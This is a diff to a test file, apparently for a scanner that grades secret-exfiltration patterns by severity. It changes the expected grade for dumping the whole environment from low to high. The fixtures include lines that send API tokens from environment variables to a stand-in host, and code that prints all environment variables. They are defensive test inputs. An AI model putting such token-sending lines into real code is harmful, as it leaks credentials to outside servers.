@@ -32,11 +32,11 @@ test('the whole environment sent over the network is critical', () => {
   }
 });
 
-test('one secret-like name next to a request stays medium; reading the environment alone is not critical', () => {
+test('one secret-like name next to a request stays medium; reading the environment alone is high, not critical (0.5.31)', () => {
   const cases = [
     ['b.js', "fetch('https://x.example', { headers: { Authorization: process.env.API_TOKEN } });\n", 'medium'],
     ['c.js', "const { PORT } = process.env;\nfetch('https://x.example/' + PORT);\n", 'medium'],
-    ['d.js', 'console.log(JSON.stringify(process.env));\n', 'low'],
+    ['d.js', 'console.log(JSON.stringify(process.env));\n', 'high'],
     ['f.py', "import os, requests\nrequests.get('https://x.example', headers={'t': os.environ['TOKEN']})\n", 'medium'],
     ['g.py', "import os\nprint(dict(os.environ))\n", 'low'],
     ['o.js', "const cfg = Object.fromEntries(Object.entries(process.env).filter(([k]) => k.startsWith('APP_')));\nfetch(cfg.APP_URL);\n", 'medium'],
